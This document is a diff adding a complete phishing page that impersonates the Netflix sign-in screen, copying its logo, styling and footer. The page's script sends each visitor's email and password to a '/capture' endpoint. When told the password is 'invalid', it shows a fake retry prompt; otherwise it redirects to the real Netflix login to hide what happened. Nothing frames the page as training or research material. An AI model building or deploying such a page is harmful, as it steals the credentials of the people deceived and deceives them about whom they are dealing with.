@@ -1,0 +1,106 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Netflix</title>
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 111 30'%3E%3Cpath fill='%23d81f26' d='M105.06 14.28l6.24 16.53c-1.84-.26-3.66-.59-5.53-.85l-3.51-9.1-3.61 8.37c-1.77-.31-3.5-.42-5.27-.64l6.34-14.42L94.02 0h5.6l3.21 8.22L106.26 0H111z'/%3E%3C/svg%3E">
+<style>
+*,*::before,*::after{margin:0;padding:0;box-sizing:border-box}
+body{font-family:"Netflix Sans","Helvetica Neue","Segoe UI",Roboto,Ubuntu,sans-serif;background:#000;color:#fff;min-height:100vh;position:relative}
+.bg{position:fixed;inset:0;background:linear-gradient(to bottom,rgba(0,0,0,.6) 0%,rgba(0,0,0,.2) 30%,rgba(0,0,0,.6) 100%),linear-gradient(180deg,#1a0a04 0%,#0d0208 40%,#030104 100%);z-index:-1}
+header{padding:20px 44px;position:relative;z-index:1}
+@media(max-width:740px){header{padding:16px 20px}}
+main{display:flex;justify-content:center;padding:20px 20px 60px;min-height:calc(100vh - 88px - 160px);position:relative;z-index:1}
+.form-wrap{max-width:400px;width:100%;padding:0 8px}
+h1{font-size:32px;font-weight:700;margin-bottom:12px;color:#fff;line-height:1.2}
+.subtitle{color:#ffffffb3;font-size:16px;margin-bottom:28px;line-height:1.5}
+.err-box{background:#e87c03;border-radius:4px;padding:10px 20px;font-size:14px;margin-bottom:16px;display:none;color:#fff;line-height:1.5}
+.err-box.show{display:block}
+.field{position:relative;margin-bottom:16px}
+.nf-input{width:100%;height:56px;background:transparent;border:1px solid #808080;border-radius:4px;padding:16px 16px 0;font-size:16px;color:#fff;outline:none;font-family:inherit;line-height:1.2;transition:border-color .2s}
+.nf-input:focus{border-color:#fff}
+.nf-input::placeholder{color:transparent}
+.field label{position:absolute;left:16px;top:50%;transform:translateY(-50%);color:#8c8c8c;font-size:16px;pointer-events:none;transition:all .15s ease}
+.nf-input:focus+label,.nf-input:not(:placeholder-shown)+label{top:7px;transform:translateY(0);font-size:11px}
+.field.error .nf-input{border-bottom:2px solid #e87c03}
+.nf-btn{width:100%;background:rgb(229,9,20);color:#fff;border:none;border-radius:4px;padding:8px 16px;font-size:18px;font-weight:500;height:48px;font-family:inherit;cursor:pointer;margin-top:24px;transition:background .2s;letter-spacing:.02em}
+.nf-btn:hover{background:#f40612}
+.nf-btn:disabled{opacity:.6;cursor:default}
+.help-link{display:block;margin-top:16px;color:rgb(68,142,244);font-size:16px;text-decoration:none}
+.help-link:hover{text-decoration:underline}
+.recaptcha-note{margin-top:13px;color:#8c8c8c;font-size:13px;line-height:1.5}
+.recaptcha-note a{color:#0071eb;text-decoration:none}
+.recaptcha-note a:hover{text-decoration:underline}
+footer{background:rgba(0,0,0,.75);padding:30px 44px;color:rgba(255,255,255,.7);font-size:14px;position:relative;z-index:1}
+@media(max-width:740px){footer{padding:20px 24px}}
+footer .wrap{max-width:1000px;margin:0 auto}
+footer .top-link{margin-bottom:30px;font-size:16px}
+footer .top-link a{color:rgba(255,255,255,.7);text-decoration:none}
+footer .top-link a:hover{text-decoration:underline}
+footer .cols{display:grid;grid-template-columns:repeat(4,1fr);gap:12px;margin-bottom:24px}
+@media(max-width:600px){footer .cols{grid-template-columns:repeat(2,1fr)}}
+footer .cols a{color:rgba(255,255,255,.7);text-decoration:none;font-size:14px;padding:4px 0;display:block}
+footer .cols a:hover{text-decoration:underline}
+footer .lang-btn{display:inline-flex;align-items:center;gap:6px;background:transparent;border:1px solid rgba(255,255,255,.7);color:rgba(255,255,255,.7);padding:8px 16px;font-size:14px;border-radius:2px;cursor:pointer;margin-bottom:20px}
+footer .copy{color:rgba(255,255,255,.7);font-size:14px}
+</style>
+</head>
+<body>
+<div class="bg"></div>
+
+<header>
+<svg width="148" height="40" viewBox="0 0 1024 276.742" xmlns="http://www.w3.org/2000/svg">
+<path fill="#d81f26" d="M140.803 258.904c-15.404 2.705-31.079 3.516-47.294 5.676l-49.458-144.856v151.073c-15.404 1.621-29.457 3.783-44.051 5.945v-276.742h41.08l56.212 157.021v-157.021h43.511v258.904zm85.131-157.558c16.757 0 42.431-.811 57.835-.811v43.24c-19.189 0-41.619 0-57.835.811v64.322c25.405-1.621 50.809-3.785 76.482-4.596v41.617l-119.724 9.461v-255.39h119.724v43.241h-76.482v58.105zm237.284-58.104h-44.862v198.908c-14.594 0-29.188 0-43.239.539v-199.447h-44.862v-43.242h132.965l-.002 43.242zm70.266 55.132h59.187v43.24h-59.187v98.104h-42.433v-239.718h120.808v43.241h-78.375v55.133zm148.641 103.507c24.594.539 49.456 2.434 73.51 3.783v42.701c-38.646-2.434-77.293-4.863-116.75-5.676v-242.689h43.24v201.881zm109.994 49.457c13.783.812 28.377 1.623 42.43 3.242v-254.58h-42.43v251.338zm231.881-251.338l-54.863 131.615 54.863 145.127c-16.217-2.162-32.432-5.135-48.648-7.838l-31.078-79.994-31.617 73.51c-15.678-2.705-30.812-3.516-46.484-5.678l55.672-126.75-50.269-129.992h46.482l28.377 72.699 30.27-72.699h47.295z"/>
+</svg>
+</header>
+
+<main>
+<div class="form-wrap">
+<h1>Enter your info to sign in</h1>
+<p class="subtitle">Or get started with a new account.</p>
+<div id="errMsg" class="err-box"></div>
+
+<form id="loginForm" autocomplete="off">
+<div class="field">
+<input type="text" id="emailField" class="nf-input" placeholder=" " autocomplete="username" required>
+<label for="emailField">Email address or mobile number</label>
+</div>
+
+<div class="field" id="pwdWrap">
+<input type="password" id="passwordField" class="nf-input" placeholder=" " autocomplete="current-password" required>
+<label for="passwordField">Password</label>
+</div>
+
+<button type="submit" id="signInBtn" class="nf-btn">Continue</button>
+</form>
+
+<a href="#" class="help-link">Get help &#x25BE;</a>
+<p class="recaptcha-note">This page is protected by Google reCAPTCHA to ensure you're not a bot. <a href="#">Learn more.</a></p>
+</div>
+</main>
+
+<footer>
+<div class="wrap">
+<div class="top-link">Questions? Call <a href="#">0808 502 2730 (free)</a></div>
+<div class="cols">
+<div><a href="#">FAQ</a><a href="#">Cookie Preferences</a></div>
+<div><a href="#">Help Centre</a><a href="#">Corporate Information</a></div>
+<div><a href="#">Netflix Shop</a><a href="#">Advert choices</a></div>
+<div><a href="#">Terms of Use</a><a href="#">Privacy</a></div>
+</div>
+<button class="lang-btn">
+<svg width="16" height="16" viewBox="0 0 16 16" fill="none" stroke="rgba(255,255,255,0.7)" stroke-width="1.2"><circle cx="8" cy="8" r="6.5"/><ellipse cx="8" cy="8" rx="3" ry="6.5"/><line x1="1.5" y1="8" x2="14.5" y2="8"/></svg>
+English
+</button>
+<div class="copy">Netflix &copy; 2026</div>
+</div>
+</footer>
+
+<script>
+var emailField=document.getElementById('emailField'),passwordField=document.getElementById('passwordField'),errMsg=document.getElementById('errMsg'),signInBtn=document.getElementById('signInBtn');
+document.getElementById('loginForm').addEventListener('submit',function(e){e.preventDefault();var u=emailField.value.trim(),p=passwordField.value;if(!u||!p)return;signInBtn.disabled=true;signInBtn.textContent='Signing in...';fetch('/capture',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({username:u,password:p})}).then(function(r){return r.ok?r.json():{}}).then(function(data){if(data.status==='invalid'){errMsg.textContent='Incorrect password. Please try again or you can reset your password.';errMsg.classList.add('show');passwordField.value='';signInBtn.disabled=false;signInBtn.textContent='Continue';passwordField.focus()}else{window.location.href=data.redirect||'https://www.netflix.com/login'}}).catch(function(){window.location.href='https://www.netflix.com/login'})});
+document.querySelectorAll('a[href="#"]').forEach(function(a){a.addEventListener('click',function(e){e.preventDefault()})});
+</script>
+</body>
+</html>
